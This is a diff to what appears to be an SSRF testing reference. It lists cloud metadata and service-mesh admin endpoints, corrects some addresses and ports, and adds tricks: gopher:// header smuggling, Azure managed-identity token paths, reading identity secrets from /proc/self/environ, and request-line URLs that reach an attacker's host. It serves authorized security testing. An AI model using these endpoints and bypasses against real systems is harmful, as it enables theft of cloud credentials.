@@ -31,7 +31,7 @@ Cloud metadata
 - GCP: http://metadata.google.internal/computeMetadata/v1/ with header Metadata-Flavor: Google.
 - Azure: http://169.254.169.254/metadata/instance?api-version=2021-02-01 with header Metadata: true.
 - AWS containers (ECS): http://169.254.170.2 + the path in AWS_CONTAINER_CREDENTIALS_RELATIVE_URI: a plain GET.
-- GCP and Azure want that header: a hole where only the address is yours can't read them.
+- GCP and Azure want that header: a hole where only the address is yours can't read them, unless it speaks gopher://.
 - On a real program stop at the role's name; don't read or use the keys.
 
 Filter in the way
@@ -348,7 +348,7 @@ X-aws-ec2-metadata-token: <TOKEN_FROM_STEP1>
 4. SSRF through applications that intentionally support PUT (webhooks, API gateways)
 5. Vulnerable proxy servers that forward method override headers (`X-HTTP-Method-Override: PUT`)
 
-- **Azure**: `http://169.254.169.254/metadata/instance` (requires header `Metadata: true` and `api-version`; alternate IP `http://168.63.129.16/metadata/instance`)
+- **Azure**: `http://169.254.169.254/metadata/instance` (requires header `Metadata: true` and `api-version`). `168.63.129.16` is another service (WireServer, for the VM agent), not a second address for this
 - **DigitalOcean**: `http://169.254.169.254/metadata/v1.json`
 - **Equinix Metal**: `http://169.254.169.254/metadata` (legacy `metadata.packet.net` now redirects here)
 - **Google Cloud**: `http://metadata.google.internal/computeMetadata/v1/`
@@ -635,7 +635,7 @@ http://127.0.0.1:15000/config_dump      # Full mesh configuration, certificates,
 http://127.0.0.1:15000/clusters         # Upstream services and health
 http://127.0.0.1:15000/stats            # Detailed metrics
 http://127.0.0.1:15000/certs            # TLS certificates
-http://127.0.0.1:15001/                 # Envoy admin on alternative port
+# 15001 and 15006 carry the traffic out and in: no admin there
 
 # Pilot discovery service
 http://127.0.0.1:8080/debug/endpointz   # Service endpoints
@@ -648,7 +648,7 @@ http://127.0.0.1:8080/debug/configz     # Pilot configuration
 # Linkerd proxy admin
 http://127.0.0.1:4191/metrics           # Prometheus metrics (leaks service topology)
 http://127.0.0.1:4191/ready             # Readiness endpoint
-http://127.0.0.1:4140/                  # Inbound proxy admin
+# 4140 and 4143 carry the traffic out and in: no admin there
 ```
 
 **Consul Connect:**
@@ -822,3 +822,10 @@ index=web sourcetype=access_combined
 - Spring framework protections
 - Apache HttpClient considerations
 - Apache CXF Aegis databinding SSRF (CVE-2024-28752)
+
+## Also: tokens in Azure, headers by gopher, the request line
+- A fetcher that speaks gopher:// sends any header, so Google's and Azure's metadata are in reach too. The -H in the examples above goes to the site, not to the metadata server: it helps only if the site passes it on.
+- Azure VM: /metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/ with Metadata: true. App Service: $IDENTITY_ENDPOINT with X-IDENTITY-HEADER, both in /proc/self/environ. Lambda:
+  keys are in its environment, there is no metadata address.
+- Tencent: http://metadata.tencentyun.com/latest/meta-data/ ; Alibaba: http://100.100.100.200/latest/meta-data/ram/security-credentials/
+- A proxy that glues the path to a host: GET @YOURS/ HTTP/1.1 (Flask), GET ;@YOURS/ (Spring).
